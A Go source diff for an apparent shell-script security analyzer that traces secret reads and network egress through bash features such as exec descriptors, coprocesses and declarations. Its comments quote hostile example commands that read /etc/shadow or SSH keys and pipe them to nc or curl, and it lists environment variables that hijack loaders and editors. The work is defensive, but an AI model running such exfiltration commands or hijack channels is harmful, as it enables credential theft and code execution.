@@ -209,6 +209,27 @@ type interp struct {
 	// really is (Finding 23).
 	socketFD map[string]string
 
+	// fdFile maps a file descriptor to the file an `exec N<FILE` redirection
+	// bound it to, so a later read of /dev/fd/N, /proc/self/fd/N or
+	// /dev/stdin resolves to that file and its secret label (Finding 94).
+	fdFile map[string]string
+	// fdDest records, per descriptor, the write destination a bare `exec
+	// N>DEST` bound it to for the rest of the program: the effect index of
+	// the destination and its path (a file) — a socket destination is a
+	// NetEgress effect. Every later statement's output provenance is joined
+	// onto it, since the commands inherit the descriptor (Finding 79).
+	fdDest map[string]fdDestination
+	// persistFD is set while the redirections of a bare `exec` statement are
+	// walked: those are the redirections that outlive the statement.
+	persistFD bool
+	// coprocs maps a coprocess name (COPROC when unnamed) to the NetEgress
+	// effect indexes its body emitted: a later write into its stdin pipe
+	// (`>&${NAME[1]}`) is what the body sends, so the write's provenance is
+	// joined onto those effects (Finding 95).
+	coprocs map[string][]int
+	// payloadDepth bounds the nesting of command-operand programs.
+	payloadDepth int
+
 	// stmtRedirs accumulates the resolved redirections of the statement
 	// currently executing; cmdRedirs is the snapshot taken once the statement's
 	// own redirections are done, which the command dispatched by that statement
@@ -289,14 +310,17 @@ func newInterpVars(src string, prog *Program, r Resolver, f *syntax.File, vars m
 		}
 		it.state.SetKnown(name, value, engine.TaintBottom())
 	}
-	if prog != nil {
-		for n, fn := range prog.Funcs {
-			it.state.Funcs[n] = fn
-		}
-		// Aliases are intentionally NOT preloaded: bash applies an alias only
-		// from the point it is declared, so they are installed by the `alias`
-		// builtin as the program executes (see builtinState). Preloading them
-		// would let a later declaration rewrite an earlier use.
+	// Aliases and functions are intentionally NOT preloaded: bash applies an
+	// alias only from the point it is declared, and a function definition only
+	// when the definition statement executes. Preloading them would let a later
+	// (or never-executed) declaration rewrite an earlier use — a dead
+	// `if false; then curl() { :; }; fi` would shadow the real curl (Finding 4).
+	// `execFuncDecl` installs each function into the executable table as its
+	// definition runs, and the `alias` builtin installs aliases as it executes.
+	if prog != nil && prog.Variant == POSIX {
+		// POSIX sh has no shopt: aliases are expanded by default there, while
+		// bash requires `shopt -s expand_aliases` in a non-interactive shell.
+		it.state.ExpandAliases = true
 	}
 	return it
 }
@@ -331,13 +355,26 @@ func (it *interp) step() {
 // rewrite that use; the interpreter installs aliases as the `alias` builtin
 // executes, and this view keeps the binder's own alias resolution in step.
 func (it *interp) resolutionProgram() *Program {
-	if it.prog == nil || len(it.prog.Aliases) == 0 {
+	if it.prog == nil {
 		return it.prog
 	}
 	p := *it.prog
 	p.Aliases = make(map[string]*Alias, len(it.state.Aliases))
-	for n, v := range it.state.Aliases {
-		p.Aliases[n] = &Alias{Name: n, Value: v}
+	// bash expands aliases in a non-interactive shell only under
+	// `shopt -s expand_aliases` (POSIX sh always does), so the binder's alias
+	// table is populated only when the option is on; otherwise `alias cat=echo`
+	// would still rewrite the following `cat` (Finding 35).
+	if it.state.ExpandAliases {
+		for n, v := range it.state.Aliases {
+			p.Aliases[n] = &Alias{Name: n, Value: v}
+		}
+	}
+	// Functions, like aliases, resolve only from the point their definition
+	// executed (Finding 4): the binder's function-shadow test must consult the
+	// executable table, not every body in the file.
+	p.Funcs = make(map[string]*Func, len(it.state.Funcs))
+	for n, v := range it.state.Funcs {
+		p.Funcs[n] = v
 	}
 	return &p
 }
@@ -623,6 +660,51 @@ var execEnvVars = map[string]bool{
 	// (core.pager, core.editor, core.sshCommand, core.askPass, diff.external)
 	// would run a program. The whole channel is therefore a code-execution sink.
 	"GIT_CONFIG_PARAMETERS": true,
+	// Loader and template channels (Finding 16): DYLD_INSERT_LIBRARIES and
+	// LD_LIBRARY_PATH make the dynamic loader open an attacker-supplied
+	// library, and GIT_TEMPLATE_DIR seeds a new repository with hooks that the
+	// next commit executes. None names a program on the command line, so each
+	// was reported as a bounded EnvWrite while code ran.
+	"DYLD_INSERT_LIBRARIES": true,
+	"DYLD_LIBRARY_PATH":     true,
+	"LD_LIBRARY_PATH":       true,
+	"GIT_TEMPLATE_DIR":      true,
+	// Program-lookup and configuration channels of git (Findings 46/69/70):
+	// GIT_EXEC_PATH names the directory git searches for its own helpers
+	// (`git-remote-https`, `git-<subcommand>`), so a program under the
+	// attacker's directory runs in place of the transport; GIT_DIR and
+	// GIT_COMMON_DIR relocate the repository, whose $GIT_DIR/hooks the
+	// hook-bearing subcommands execute; XDG_CONFIG_HOME relocates the second
+	// user configuration file ($XDG_CONFIG_HOME/git/config), whose
+	// core.hooksPath/core.pager/alias.* keys run programs. A directory or a
+	// configuration file names no single program, so the executed subject is
+	// left unresolved (⊤); GIT_DIR/GIT_COMMON_DIR keep the directory as the
+	// target, exactly as `core.hooksPath=DIR` does.
+	"GIT_EXEC_PATH":   true,
+	"GIT_DIR":         true,
+	"GIT_COMMON_DIR":  true,
+	"XDG_CONFIG_HOME": true,
+	// Editor channels of the privilege and version-control clients (Findings
+	// 71/72/75): sudoedit runs SUDO_EDITOR before VISUAL/EDITOR (man sudo),
+	// hg runs HGEDITOR/HGMERGE, svn runs SVN_EDITOR, cvs runs CVS_EDITOR, and
+	// bash's `fc` runs FCEDIT (zsh: HISTEDITOR). Each executed a program while
+	// the report stayed a bounded EnvWrite.
+	"SUDO_EDITOR": true,
+	"SVN_EDITOR":  true,
+	"HGEDITOR":    true,
+	"HGMERGE":     true,
+	"CVS_EDITOR":  true,
+	"FCEDIT":      true,
+	"HISTEDITOR":  true,
+}
+
+// execEnvOpaqueVars are the exec-environment channels whose value is a
+// directory or a configuration location rather than a program: the runtime
+// executes whatever program sits under it, which the value does not name, so
+// the effect is ⊤ even for a statically known value (Findings 46/70).
+var execEnvOpaqueVars = map[string]bool{
+	"GIT_EXEC_PATH":   true,
+	"XDG_CONFIG_HOME": true,
 }
 
 // gitConfigEnvPrefix is the family GIT_CONFIG_COUNT/GIT_CONFIG_KEY_<n>/
@@ -682,6 +764,14 @@ func ExecEnvVar(name string) bool {
 // a caller that holds a normalized assignment — the binder's copy of the shell's
 // assignment channels — lowers it with the same rules instead of re-deriving
 // them.
+// execEnvValueIsCommandLine reports whether an exec-environment value spells a
+// command line rather than a single program: whitespace or a shell operator
+// means the runtime splits or interprets it, so its effects cannot be bounded
+// by the program name alone (Finding 33).
+func execEnvValueIsCommandLine(val string) bool {
+	return strings.ContainsAny(val, " \t\n|;&$`<>")
+}
+
 func ExecEnvEffect(name, val string, known bool, taint engine.Taint) (engine.Effect, bool) {
 	if !ExecEnvVar(name) {
 		return engine.Effect{}, false
@@ -719,9 +809,12 @@ func ExecEnvEffect(name, val string, known bool, taint engine.Taint) (engine.Eff
 		}, true
 	}
 	target := engine.ScopeTop()
-	if known && val != "" && !strings.HasPrefix(val, "-") {
+	if known && val != "" && !strings.HasPrefix(val, "-") && !execEnvValueIsCommandLine(val) && !execEnvOpaqueVars[name] {
 		// The value names the program (a path or a bare command name). An
-		// option string (-agentlib:…) names no subject of its own.
+		// option string (-agentlib:…) names no subject of its own, and a value
+		// that spells a whole command line (`EDITOR='cat /etc/shadow | nc evil
+		// 1'`) is interpreted by the runtime rather than exec'd as one program,
+		// so it stays ⊤ (Finding 33).
 		target = engine.ScopeOf(val)
 	}
 	return engine.Effect{
@@ -887,7 +980,10 @@ func (it *interp) execStmt(s *syntax.Stmt) {
 	// this statement's standard input; the contribution is scoped to the
 	// statement so it cannot leak into a following one.
 	savedInTaint, savedInFed := it.stdinTaint, it.stdinFed
-	// The resolved redirections of this statement feed the command it dispatches
+	// A here-string/here-document also pins the input's TEXT for the statement
+	// (a stdin-operand consumer reads it); it is scoped like the taint.
+	savedInText, savedInTextKnown := it.stdin, it.stdinKnown
+	// The resolved redirections of this statement feed the command it dispatchs
 	// (Command.Redirs); they are scoped the same way, so a nested statement —
 	// a command substitution expanding redirects of its own — can never leak
 	// into the enclosing command's view.
@@ -896,16 +992,34 @@ func (it *interp) execStmt(s *syntax.Stmt) {
 	// a substitution is executed once per statement, and a /dev/tcp sink is
 	// tainted at the end of the statement that opened it.
 	savedDone, savedEgress := it.substDone, it.pendingEgress
+	savedPersist := it.persistFD
 	defer func() {
 		it.stdinTaint, it.stdinFed = savedInTaint, savedInFed
+		it.stdin, it.stdinKnown = savedInText, savedInTextKnown
 		it.stmtRedirs, it.cmdRedirs = savedStmtRedirs, savedCmdRedirs
 		it.substDone, it.pendingEgress = savedDone, savedEgress
+		it.persistFD = savedPersist
 	}()
 	it.stmtRedirs = nil
 	it.substDone = map[syntax.Node]bool{}
 	it.pendingEgress = nil
-	for _, r := range s.Redirs {
-		it.redir(r)
+	// A bare `exec` applies its redirections to the shell itself, so they
+	// outlive the statement: the redirection walk below records them
+	// (Finding 79).
+	it.persistFD = bareExec(s.Cmd)
+	// bash performs a simple command's assignments before its redirections, so
+	// `F=/etc/shadow read x < $F` reads /etc/shadow: the prefix assignments are
+	// bound for the duration of the redirection walk (Finding 114). execCall
+	// binds them again for the command itself.
+	if restore := it.previewPrefixAssigns(s.Cmd); len(restore) > 0 {
+		for _, r := range s.Redirs {
+			it.redir(r)
+		}
+		it.restoreVars(restore)
+	} else {
+		for _, r := range s.Redirs {
+			it.redir(r)
+		}
 	}
 	it.cmdRedirs = it.stmtRedirs
 	if s.Cmd == nil {
@@ -925,6 +1039,7 @@ func (it *interp) execStmt(s *syntax.Stmt) {
 		// Launching a job succeeds regardless of the job's own exit status.
 		it.status, it.statusKnown = 0, true
 		it.applyEgressTaint()
+		it.applyPersistentFD(effStart)
 		return
 	}
 	it.execCommand(s.Cmd)
@@ -932,6 +1047,9 @@ func (it *interp) execStmt(s *syntax.Stmt) {
 	// carries; now that the command has been bound, join that provenance onto
 	// the sink it fed (Finding 23).
 	it.applyEgressTaint()
+	// … and onto the descriptors a bare `exec` bound earlier, which this
+	// command inherited (Finding 79).
+	it.applyPersistentFD(effStart)
 	// `! cmd` inverts the command's exit status (bash semantics), which decides
 	// the reachable branch of a following if / && / || / while.
 	if s.Negated && it.statusKnown {
@@ -984,9 +1102,18 @@ func (it *interp) execCommand(c syntax.Command) {
 		savedCtl := it.ctl
 		it.state = it.state.Clone()
 		it.ctl = ctlNone
+		// The body's network egress is what a later write into the coprocess's
+		// stdin pipe feeds, so its effects are remembered under the coprocess's
+		// name (Finding 95).
+		effStart := len(it.effs)
 		if c.Stmt != nil {
 			it.execStmt(c.Stmt)
 		}
+		coproc := ""
+		if v, ok := literalOf(c.Name); ok {
+			coproc = v
+		}
+		it.recordCoproc(coproc, effStart)
 		it.state = saved
 		it.ctl = savedCtl
 	case *syntax.ArithmCmd:
@@ -1094,7 +1221,14 @@ func (it *interp) execPipeline(b *syntax.BinaryCmd) {
 		it.stdinFed = inFed || i > 0
 		savedState := it.state
 		savedCtl := it.ctl
-		it.state = it.state.Clone()
+		// With `shopt -s lastpipe` the last stage of a (multi-stage) pipeline
+		// runs in the current shell, not a subshell, so its assignments
+		// (mapfile/read) persist after the pipeline (Finding 122). Every other
+		// stage keeps its own copy of Σ and the enclosing state is restored.
+		lastInShell := it.state.Lastpipe && len(stages) > 1 && i == len(stages)-1
+		if !lastInShell {
+			it.state = it.state.Clone()
+		}
 		// Each pipeline stage runs in its own subshell; confine any control-flow
 		// signal it raises so it cannot abort the enclosing statement list.
 		it.ctl = ctlNone
@@ -1102,7 +1236,9 @@ func (it *interp) execPipeline(b *syntax.BinaryCmd) {
 		effStart := len(it.effs)
 		it.execStmt(st)
 		out, ok, outTaint := it.stdout, it.stdoutKnown, it.stdoutTaint
-		it.state = savedState
+		if !lastInShell {
+			it.state = savedState
+		}
 		it.ctl = savedCtl
 		in, inKnown, inTaint = out, ok, outTaint
 		// The value flowing to the next stage came from a network egress when
@@ -1264,6 +1400,34 @@ func (it *interp) execWhile(c *syntax.WhileClause) {
 	}
 }
 
+// wordHasAssignExpansion reports whether a word contains a parameter expansion
+// that assigns to its variable (`${w:=word}`/`${w=word}`), whose output the
+// analysis collapses to an empty field.
+func wordHasAssignExpansion(w *syntax.Word) bool {
+	if w == nil {
+		return false
+	}
+	found := false
+	var walk func([]syntax.WordPart)
+	walk = func(parts []syntax.WordPart) {
+		for _, p := range parts {
+			switch pp := p.(type) {
+			case *syntax.ParamExp:
+				if pp.Exp != nil && (pp.Exp.Op == syntax.AssignUnset || pp.Exp.Op == syntax.AssignUnsetOrNull) {
+					found = true
+				}
+				if pp.Exp != nil && pp.Exp.Word != nil {
+					walk(pp.Exp.Word.Parts)
+				}
+			case *syntax.DblQuoted:
+				walk(pp.Parts)
+			}
+		}
+	}
+	walk(w.Parts)
+	return found
+}
+
 func (it *interp) execFor(c *syntax.ForClause) {
 	it.loopDepth++
 	defer func() { it.loopDepth-- }()
@@ -1286,7 +1450,12 @@ func (it *interp) execFor(c *syntax.ForClause) {
 		for _, w := range loop.Items {
 			assumed = assumed || it.wordAssumed(w)
 			ew := it.expandFields(w)
-			if !ew.known {
+			if !ew.known || wordHasAssignExpansion(w) {
+				// `${w:=$(cat ~/.ssh/id_rsa)}` assigns the substitution's
+				// stdout to w; the analysis collapses that output to "", so the
+				// item list would be empty and the loop body would never be
+				// analysed. Treat the item as unknown so the body runs and the
+				// substitution's reads are reported (Finding 38).
 				known = false
 			}
 			vals = append(vals, ew.fields...)
@@ -1366,6 +1535,18 @@ func (it *interp) execCase(c *syntax.CaseClause) {
 			it.execStmts(item.Stmts)
 		}
 		it.markTop("case subject is not statically decidable")
+		return
+	}
+	if it.state.NoCaseMatch {
+		// `shopt -s nocasematch` makes the pattern match case-insensitively,
+		// so the arm that looks unmatched (`foo` vs FOO) is the one bash runs.
+		// The analysis has no case-folding pattern engine, so every arm is
+		// executed and the report is ⊤ rather than silently dropping the arm
+		// bash would take (Finding 36).
+		for _, item := range c.Items {
+			it.execStmts(item.Stmts)
+		}
+		it.markTop("case matching is case-insensitive (nocasematch)")
 		return
 	}
 	defIdx := -1
@@ -1476,7 +1657,42 @@ func (it *interp) casePattern(p *syntax.Word) (string, bool) {
 	if bad {
 		return "", false
 	}
+	// A quoted pattern is literal: `'[a-z]'` matches the six characters, not a
+	// character class, and `"*"` matches a literal asterisk (Finding 37). The
+	// expansion removed the quotes, so the metacharacters are re-escaped.
+	if wordHasQuotedPart(p) {
+		out = escapeGlobMeta(out)
+	}
 	return out, true
+}
+
+// wordHasQuotedPart reports whether a pattern word carries a single- or
+// double-quoted part, whose text is literal rather than glob syntax.
+func wordHasQuotedPart(p *syntax.Word) bool {
+	if p == nil {
+		return false
+	}
+	for _, part := range p.Parts {
+		switch part.(type) {
+		case *syntax.SglQuoted, *syntax.DblQuoted:
+			return true
+		}
+	}
+	return false
+}
+
+// escapeGlobMeta backslash-escapes the glob metacharacters so a literal
+// pattern is matched as the characters it spells.
+func escapeGlobMeta(s string) string {
+	var b strings.Builder
+	for _, r := range s {
+		switch r {
+		case '*', '?', '[', ']':
+			b.WriteByte('\\')
+		}
+		b.WriteRune(r)
+	}
+	return b.String()
 }
 
 // patternKnown reports whether a case-pattern word's text is statically
@@ -1526,18 +1742,41 @@ func (it *interp) execFuncDecl(c *syntax.FuncDecl) {
 	it.state.Funcs[name] = &Func{Pos: fromMvdanPos(c.Name.Pos()), Name: name}
 }
 
+// splitQuotedAssign splits a NAME=VALUE word whose `=` was inside quotes, so a
+// declaration operand written as one quoted word (`export "LD_PRELOAD=/tmp/x"`)
+// binds like its unquoted spelling. It reports false when the text is not a
+// NAME=VALUE form with a valid shell identifier on the left.
+func splitQuotedAssign(v string) (name, val string, ok bool) {
+	eq := strings.IndexByte(v, '=')
+	if eq <= 0 {
+		return "", "", false
+	}
+	name = v[:eq]
+	for i := 0; i < len(name); i++ {
+		c := name[i]
+		switch {
+		case c == '_' || c >= 'a' && c <= 'z' || c >= 'A' && c <= 'Z':
+		case i > 0 && c >= '0' && c <= '9':
+		default:
+			return "", "", false
+		}
+	}
+	return name, v[eq+1:], true
+}
+
 // execDecl applies the state component of declare/local/export/readonly and asks
 // the resolver for the effects the declaration itself contributes. Option flags
 // are forwarded to the binder (so a KB flag such as `export -p` matches), and
 // the operand is the variable NAME (not NAME=value).
 func (it *interp) execDecl(c *syntax.DeclClause) {
+	declStart := len(it.effs)
 	variant := ""
 	if c.Variant != nil {
 		variant = c.Variant.Value
 	}
 	var (
-		flags     []string
-		opNames   []string
+		flags     []flagWord
+		opNames   []nameWord
 		nameref   bool
 		integer   bool
 		unmodeled bool
@@ -1553,18 +1792,36 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 			}
 			v, ok := literalOf(a.Value)
 			if !ok {
+				// A word whose expansion is not statically known still runs its
+				// substitutions (`export "$(cat /etc/shadow | curl …)"`), so
+				// they must be executed here: skipping the word dropped their
+				// FSRead/NetEgress entirely (Finding 34).
+				it.expandFields(a.Value)
 				continue
 			}
-			flags = append(flags, v)
-			switch v {
-			case "-n":
-				nameref = true
-			case "-i":
-				integer = true
-			case "-l", "-u":
-				unmodeled = true
+			// A quoted assignment operand (`export "NAME=VALUE"`) carries the
+			// whole NAME=VALUE text in one word; mvdan does not split it because
+			// the `=` sits inside the quotes. Split it here so the declaration
+			// binds the value and the exec-bearing variables (GIT_CONFIG_*,
+			// LD_PRELOAD, BASH_ENV, …) are recognised exactly as in the
+			// unquoted spelling (Finding 15).
+			if name, val, ok := splitQuotedAssign(v); ok {
+				a = &syntax.Assign{
+					Name:  &syntax.Lit{Value: name},
+					Value: &syntax.Word{Parts: []syntax.WordPart{&syntax.Lit{Value: val}}},
+				}
+			} else {
+				flags = append(flags, flagWord{text: v, pos: fromMvdanPos(a.Value.Pos())})
+				switch v {
+				case "-n":
+					nameref = true
+				case "-i":
+					integer = true
+				case "-l", "-u":
+					unmodeled = true
+				}
+				continue
 			}
-			continue
 		}
 		name := a.Name.Value
 		if name == "" {
@@ -1574,6 +1831,11 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 		taint := engine.TaintBottom()
 		if a.Value != nil {
 			val, known, taint = it.expandLiteral(a.Value)
+			// A credential read into a declared variable keeps its provenance
+			// and reports the environment read exactly as a plain assignment
+			// does (Finding 87: `export TOKEN="$GITHUB_TOKEN"`).
+			taint = taint.Join(it.envCredentialTaint(a.Value))
+			it.credentialEnvReads(nil, []*syntax.Word{a.Value})
 		}
 		if a.Array != nil {
 			// An array literal `a=( … )` expands every element, so a command or
@@ -1586,7 +1848,8 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 					continue
 				}
 				_, _, tel := it.expandLiteral(el.Value)
-				taint = taint.Join(tel)
+				taint = taint.Join(tel).Join(it.envCredentialTaint(el.Value))
+				it.credentialEnvReads(nil, []*syntax.Word{el.Value})
 			}
 			known = false
 		}
@@ -1597,7 +1860,7 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 			e := it.markTopEffect("prompt variable " + strconv.Quote(name) + " re-executes its value")
 			it.derive(e, engine.Atom{Kind: engine.AtomLiteral, Text: name, Loc: sourceLoc(fromMvdanPos(a.Pos()), it.prog.File)})
 			it.state.SetUnknown(name, taint)
-			opNames = append(opNames, name)
+			opNames = append(opNames, nameWord{text: name, pos: fromMvdanPos(a.Pos())})
 			continue
 		}
 		// Finding 45: an `export`/`declare` of a variable whose value the
@@ -1622,6 +1885,22 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 					v.Ref = val
 				}
 			}
+		case a.Value == nil && a.Array == nil && a.Index == nil:
+			// A name-only declaration (`export S`, `declare -r S`, `declare -a
+			// S`, `readonly S`) sets an attribute; bash keeps the value the
+			// variable already holds, so its provenance must survive too
+			// (Finding 88: `S=$(cat key); export S; curl -d "$S"`). An unset
+			// name becomes the empty string. The case-fold attributes (-l/-u)
+			// rewrite the text, which is not modelled: the value becomes
+			// unknown but keeps its taint.
+			if v := it.state.Get(name); v == nil || !v.Set {
+				it.state.SetKnown(name, "", engine.TaintBottom())
+			} else if unmodeled {
+				it.state.SetUnknown(name, v.Taint)
+			}
+			if integer {
+				it.state.MarkInteger(name)
+			}
 		case unmodeled:
 			// -l/-u (case folding) are not modelled: invalidate the value.
 			it.state.SetUnknown(name, taint)
@@ -1644,17 +1923,17 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 				v.Readonly = true
 			}
 		}
-		opNames = append(opNames, name)
+		opNames = append(opNames, nameWord{text: name, pos: fromMvdanPos(a.Pos())})
 	}
 	if variant == "" || it.res == nil {
 		return
 	}
 	cmd := &Command{Pos: fromMvdanPos(c.Pos()), Name: variant, NameWord: &Word{Value: variant, Literal: true}}
 	for _, f := range flags {
-		cmd.Args = append(cmd.Args, &Word{Value: f, Literal: true})
+		cmd.Args = append(cmd.Args, &Word{Value: f.text, Literal: true, Pos: f.pos})
 	}
 	for _, n := range opNames {
-		cmd.Args = append(cmd.Args, &Word{Value: n, Literal: true})
+		cmd.Args = append(cmd.Args, &Word{Value: n.text, Literal: true, Pos: n.pos})
 	}
 	it.addCmd(cmd)
 	declRes := it.res(cmd, it.resolutionProgram())
@@ -1667,7 +1946,74 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 	// never reached the stdout-provenance fold; a following pipeline stage
 	// therefore received bottom-tainted stdin and `export -p | curl -d @- URL`
 	// paired with nothing while its `printenv` twin paired (Finding 7).
-	it.stdoutTaint = outTaintOf(declRes.Effects, it.stdinTaint)
+	//
+	// The same holds for an attribute-only dump with no operands: `declare -x`,
+	// `declare -r`, `declare -i`, `declare -a`, `typeset -x`, `declare -rx`
+	// print every exported/readonly/integer/array variable WITH its value
+	// (Finding 92), so the read is the whole environment, secret-bearing.
+	flagTexts := make([]string, 0, len(flags))
+	for _, f := range flags {
+		flagTexts = append(flagTexts, f.text)
+	}
+	if len(opNames) == 0 && declDumpsEnvironment(variant, flagTexts) {
+		e := engine.Effect{
+			Kind:       engine.KindEnvRead,
+			Target:     engine.ScopeBottom(),
+			Mode:       engine.ModeDirect,
+			Certainty:  engine.CertaintyCertain,
+			Taint:      engine.TaintOf(engine.TaintSecret),
+			Reversible: defaultReversible(engine.KindEnvRead),
+		}
+		it.effs = append(it.effs, e)
+		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: variant, Loc: sourceLoc(cmd.Pos, it.prog.File)})
+	}
+	it.stdoutTaint = it.outTaintOf(it.effs[declStart:], it.stdinTaint)
+}
+
+// flagWord and nameWord are a declaration's flag and name operands together
+// with their source position, so the why-trace cites a located token.
+type flagWord struct {
+	text string
+	pos  Pos
+}
+
+type nameWord struct {
+	text string
+	pos  Pos
+}
+
+// declDumpsEnvironment reports whether a declaration with no name operands
+// prints the variable set with its values: the explicit -p form (`declare -p`,
+// `export -p`) and the attribute-only forms of declare/typeset (`declare -x`,
+// `declare -r`, `declare -i`, `declare -a`, clusters like -rx) — but not -f
+// (functions) and not an attribute form of export/readonly, whose no-operand
+// spelling lists names without values (`export` alone prints `declare -x NAME`
+// without values in bash; the binder already covers the -p dump).
+func declDumpsEnvironment(variant string, flags []string) bool {
+	dump := false
+	for _, f := range flags {
+		if !strings.HasPrefix(f, "-") || f == "--" {
+			continue
+		}
+		body := strings.TrimLeft(f, "-")
+		if strings.ContainsAny(body, "pf") {
+			// -p prints with values (the binder's whole-environment read), -f
+			// lists functions: neither is the attribute dump.
+			if strings.Contains(body, "p") {
+				return variant == "export" || variant == "readonly" || variant == "declare" || variant == "typeset"
+			}
+			return false
+		}
+		if strings.ContainsAny(body, "xria") {
+			dump = true
+		}
+	}
+	if !dump {
+		return false
+	}
+	// `export -x`/`readonly -r` without operands do not print values; only the
+	// declare/typeset attribute forms do.
+	return variant == "declare" || variant == "typeset"
 }
 
 // ===========================================================================
@@ -1694,6 +2040,11 @@ type argWord struct {
 	// a parameter that reads a file therefore reads a path the analysis cannot
 	// name, and the binding layer reports that read as secret-bearing.
 	fromXargs bool
+	// fromProcSubst marks an operand that is a process substitution
+	// (`grep -f <(sed …)`): the operand names a data stream, not a file path,
+	// and the body's own effects already report what it reads. The binding
+	// layer must not widen the operand to an unknown file read.
+	fromProcSubst bool
 }
 
 // wordDir computes the confinement of one source word for the fields it
@@ -1717,8 +2068,24 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	it.stdout, it.stdoutKnown, it.stdoutTaint = "", false, engine.TaintBottom()
 
 	// 1. Environment assignments. A bare assignment persists in Σ; an
-	// assignment prefixing a command only applies to that command.
+	// assignment prefixing a command only applies to that command — but it DOES
+	// apply to the expansion of that command's own words (`F=/etc/shadow cat
+	// $F` reads /etc/shadow), so the value is bound for the duration of the
+	// command and restored afterwards (Finding 114).
 	var assigns []*Assign
+	// prefix is true when the assignments prefix a command word.
+	prefix := len(c.Args) > 0
+	// restore records, for every name bound only for this command, the variable
+	// as it stood before, so bash's scoping (`VAR=x cmd` leaves the shell's VAR
+	// untouched) is reproduced after dispatch — on every exit path.
+	var restore []savedVar
+	defer func() { it.restoreVars(restore) }()
+	bind := func(name string, a *syntax.Assign, val string, known bool, taint engine.Taint) {
+		if prefix {
+			restore = append(restore, it.snapshotVar(name))
+		}
+		it.bindAssignValue(name, a, val, known, taint)
+	}
 	for _, a := range c.Assigns {
 		if a == nil || a.Name == nil {
 			continue
@@ -1780,38 +2147,28 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 			e := it.markTopEffect("prompt variable " + strconv.Quote(name) + " re-executes its value")
 			it.derive(e, engine.Atom{Kind: engine.AtomLiteral, Text: name, Loc: sourceLoc(as.Pos, it.prog.File)})
 		}
-		if len(c.Args) == 0 {
-			assumed := it.wordAssumed(a.Value)
-			switch {
-			case a.Array != nil || a.Index != nil:
-				it.state.SetUnknown(name, taint)
-			case a.Append:
-				// name+=value appends to the existing value.
-				if prev := it.state.Get(name); prev != nil && prev.Set && prev.Known {
-					assumed = assumed || prev.Assumed
-					it.state.SetKnown(name, prev.Value+val, taint.Join(prev.Taint))
-				} else if prev := it.state.Get(name); prev != nil && prev.Set {
-					it.state.SetUnknown(name, taint)
-				} else {
-					it.state.SetKnown(name, val, taint)
-				}
-			case known:
-				if prev := it.state.Get(name); prev != nil && prev.Int {
-					// `declare -i x; x=1+1` — the assignment is arithmetic.
-					it.state.SetUnknown(name, taint)
-				} else {
-					it.state.SetKnown(name, val, taint)
-				}
-			default:
-				it.state.SetUnknown(name, taint)
-			}
-			it.state.markAssumed(name, assumed)
-		}
+		bind(name, a, val, known, taint)
 	}
 
 	// 2. Peel recognized wrappers (sudo, env, …) and pick up the environment
 	// they donate, reusing the normalizer's unwrapping.
 	wrappers, wEnv, start := it.norm.unwrap(c.Args)
+	// A wrapper option that changes the working directory of the command it
+	// runs (`env -C DIR CMD`, `env --chdir=DIR CMD`, `sudo --chdir DIR CMD`)
+	// moves the directory the command resolves its relative operands against,
+	// so the tracked working directory follows it for this invocation only
+	// (Finding 127). A directory the analysis cannot resolve leaves the
+	// working directory unknown rather than stale.
+	if dir, dynamic, ok := wrapperChdir(wrappers); ok {
+		savedPWD, savedAlt := it.state.PWD, it.state.CwdAlt
+		defer func() { it.state.PWD, it.state.CwdAlt = savedPWD, savedAlt }()
+		if dynamic {
+			it.cwdUnknownAt("wrapper changes to a directory that is not statically known", wrapperText(wrappers), wrapperPos(wrappers))
+		} else {
+			it.state.PWD = resolveCwd(it.state.PWD, dir)
+			it.state.CwdAlt = nil
+		}
+	}
 	for _, we := range wEnv {
 		assigns = append(assigns, we)
 		ew := envWriteEffect(we.Name, engine.TaintBottom())
@@ -1826,6 +2183,15 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 			// invocation, so the resolution state changes before it is used
 			// (Finding 90).
 			it.resolutionAssign(we.Name, false, false, we.Value.Literal, we.Value.Value)
+			// The donated variable is visible to the command's own words
+			// (`env F=/etc/shadow cat $F`, Finding 114) and to the command
+			// only, exactly like a prefix assignment.
+			restore = append(restore, it.snapshotVar(we.Name))
+			if we.Value.Literal {
+				it.state.SetKnown(we.Name, we.Value.Value, engine.TaintBottom())
+			} else {
+				it.state.SetUnknown(we.Name, we.Value.Taint)
+			}
 		}
 	}
 	rest := c.Args[start:]
@@ -1875,15 +2241,27 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 		}
 		for _, w := range rest[1:] {
 			ew := it.expandFields(w)
+			// A word that reads a credential-shaped environment variable
+			// carries the credential's label in its own provenance, so every
+			// consumer of the word's taint — the binder's file reference, the
+			// positional parameters `set --` binds (Finding 116), the operands
+			// printf -v copies into a variable (Finding 87) — sees it.
+			ew.taint = ew.taint.Join(it.envCredentialTaint(w))
 			dirW := it.wordDir(w, ew.known)
-			if !ew.known && len(ew.fields) == 0 {
+			// An expansion-assignment (`${w:=$(cat ~/.ssh/id_rsa)}`) collapses
+			// the substitution's stdout to "", so the word may expand to no
+			// field although it is "known". Keep a dynamic operand for it too,
+			// so `set -- ${w:=$(cat SECRET)}` still binds $1 to an unknown value
+			// carrying the read's provenance instead of dropping the operand
+			// (Finding 38).
+			if (!ew.known || wordHasAssignExpansion(w)) && len(ew.fields) == 0 {
 				// An unquoted, wholly-unknown expansion yields no field: keep a
 				// dynamic operand so the target degrades to ⊤, not to ⊥.
-				argvW = append(argvW, argWord{val: "", lit: false, taint: ew.taint, pos: fromMvdanPos(w.Pos()), dir: dirW})
+				argvW = append(argvW, argWord{val: "", lit: false, taint: ew.taint, pos: fromMvdanPos(w.Pos()), dir: dirW, fromProcSubst: isProcSubstWord(w)})
 				continue
 			}
 			for _, f := range ew.fields {
-				argvW = append(argvW, argWord{val: f, lit: ew.known, taint: ew.taint, pos: fromMvdanPos(w.Pos()), dir: dirW})
+				argvW = append(argvW, argWord{val: f, lit: ew.known, taint: ew.taint, pos: fromMvdanPos(w.Pos()), dir: dirW, fromProcSubst: isProcSubstWord(w)})
 			}
 		}
 	}
@@ -1908,6 +2286,12 @@ func (it *interp) execCall(c *syntax.CallExpr) {
